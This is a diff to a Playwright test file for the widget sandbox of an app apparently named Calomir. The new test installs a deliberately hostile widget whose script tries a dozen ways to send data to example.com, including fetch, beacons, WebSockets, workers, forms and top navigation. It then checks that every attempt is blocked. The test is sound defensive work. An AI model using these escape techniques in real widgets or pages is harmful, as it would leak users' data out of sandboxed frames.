@@ -422,7 +422,9 @@ for (const [id, url] of [["allowed", ${JSON.stringify(`${origin}/series/linked`)
   // Found through the widget's card, so it's this page's frame, not one from before the reload.
   await kid.getByRole("region", { name: "Linker" }).frameLocator("iframe").getByRole("button", { name: "Allowed" }).click();
   await kid.waitForURL(`${server.baseUrl}/app/${itemId}`);
-  await expect(kid.locator("iframe.frame")).toHaveAttribute("src", `${origin}/series/linked`);
+  // Calomir's frame page for the app, which frames the linked page.
+  await expect(kid.locator("iframe.frame")).toHaveAttribute("src", `/api/menu/frame/${itemId}?to=${encodeURIComponent(`${origin}/series/linked`)}`);
+  await expect(kid.frameLocator("iframe.frame").locator("iframe")).toHaveAttribute("src", `${origin}/series/linked`);
   expect(popups).toBe(0);
   expect((await admin.delete(`/api/admin/menu/entries/${itemId}`, { data: {} })).status()).toBe(204);
 
@@ -491,6 +493,64 @@ document.getElementById("leave").addEventListener("click", () => { location.href
   await expect(card.getByRole("alert")).toContainText("tried to leave its page");
   await expect(card.locator("iframe")).toHaveCount(0);
   await expect.poll(async () => JSON.stringify(await (await admin.get("/api/admin/audit")).json())).toContain("widget.frameStopped");
+
+  expect((await admin.delete(`/api/admin/widgets/${widgetId}`, { data: {} })).status()).toBe(204);
+});
+
+test("a widget can't reach a public website, by any route a page has", async ({ browser }) => {
+  // A widget that tries every way out of its frame to a public site; the browser shows which requests got there.
+  const outsider = { sdk: 1, id: "outsider", version: "1.0.0", title: "Outsider", description: "Tries to reach example.com.", ui: { entry: "index.html" }, actions: [], services: {}, settings: [] };
+  const script = `parent.postMessage({ protocol: "calomir-widget/2", type: "ready" }, "*");
+const site = "https://example.com";
+const attempt = (name, run) => { try { run(); } catch { /* Refused on the spot. */ } };
+attempt("fetch", () => { void fetch(site + "/fetch?leak=1").catch(() => undefined); });
+attempt("xhr", () => { const request = new XMLHttpRequest(); request.open("GET", site + "/xhr?leak=1"); request.send(); });
+attempt("beacon", () => { navigator.sendBeacon(site + "/beacon", "leak=1"); });
+attempt("websocket", () => { new WebSocket("wss://example.com/socket?leak=1"); });
+attempt("eventsource", () => { new EventSource(site + "/events?leak=1"); });
+attempt("image", () => { new Image().src = site + "/image.png?leak=1"; });
+attempt("style", () => { const link = document.createElement("link"); link.rel = "stylesheet"; link.href = site + "/style.css?leak=1"; document.head.append(link); });
+for (const rel of ["prefetch", "preload", "preconnect", "dns-prefetch"]) {
+  attempt(rel, () => { const link = document.createElement("link"); link.rel = rel; link.as = "image"; link.href = site + "/" + rel + "?leak=1"; document.head.append(link); });
+}
+attempt("frame", () => { const frame = document.createElement("iframe"); frame.src = site + "/frame?leak=1"; document.body.append(frame); });
+attempt("worker", () => { new Worker(site + "/worker.js?leak=1"); });
+attempt("popup", () => { window.open(site + "/popup?leak=1"); });
+attempt("form", () => { const form = document.createElement("form"); form.method = "GET"; form.action = site + "/form"; form.target = "_top"; document.body.append(form); form.submit(); });
+attempt("top", () => { top.location.href = site + "/top?leak=1"; });
+// Last, its own frame: the one a sandbox allows.
+setTimeout(() => { location.href = site + "/navigate?leak=1"; }, 1000);`;
+  const html = "<!doctype html><html><head><title>Outsider</title></head><body><p>Trying to get out</p><script type=\"module\" src=\"app.js\"></script></body></html>";
+  expect((await admin.post("/api/admin/widget-packages", { data: { data: packageBase64(outsider, { "ui/index.html": html, "ui/app.js": script }) } })).status()).toBe(201);
+  expect((await admin.put("/api/admin/widget-packages/outsider", { data: { enabled: true } })).status()).toBe(204);
+  const created = await admin.post("/api/admin/widgets", { data: { type: "outsider", title: "Outsider", allowGroups: [ids["family"]], settings: {} } });
+  expect(created.status()).toBe(201);
+  const widgetId = ((await created.json()) as { id: string }).id;
+
+  const kid = await signIn(browser, KID);
+  const context = kid.context();
+  // Anything that reaches the site is answered here (no internet needed) and counted.
+  const reached: string[] = [];
+  await context.route((url) => url.hostname === "example.com", async (route) => {
+    reached.push(route.request().url());
+    await route.fulfill({ status: 200, contentType: "text/html", body: "<p>Example Domain</p>" });
+  });
+  const refused: string[] = [];
+  context.on("requestfailed", (request) => { if (new URL(request.url()).hostname === "example.com") { refused.push(`${request.url()} ${request.failure()?.errorText ?? ""}`); } });
+  const popups: string[] = [];
+  context.on("page", (page) => { popups.push(page.url()); });
+  await kid.reload();
+  const card = kid.getByRole("region", { name: "Outsider" });
+  await card.scrollIntoViewIfNeeded();
+  await expect.poll(() => kid.frames().some((frame) => frame.url().includes("/api/widget-ui/outsider/"))).toBe(true);
+  await kid.waitForTimeout(3000);
+
+  expect(reached).toEqual([]);
+  expect(popups).toEqual([]);
+  expect(new URL(kid.url()).hostname).not.toBe("example.com");
+  await expect(card.frameLocator("iframe").getByText("Example Domain")).toHaveCount(0);
+  // The refused navigation still leaves its page: Calomir stops the widget and records it.
+  await expect(card.getByRole("alert")).toContainText("tried to leave its page");
 
   expect((await admin.delete(`/api/admin/widgets/${widgetId}`, { data: {} })).status()).toBe(204);
 });
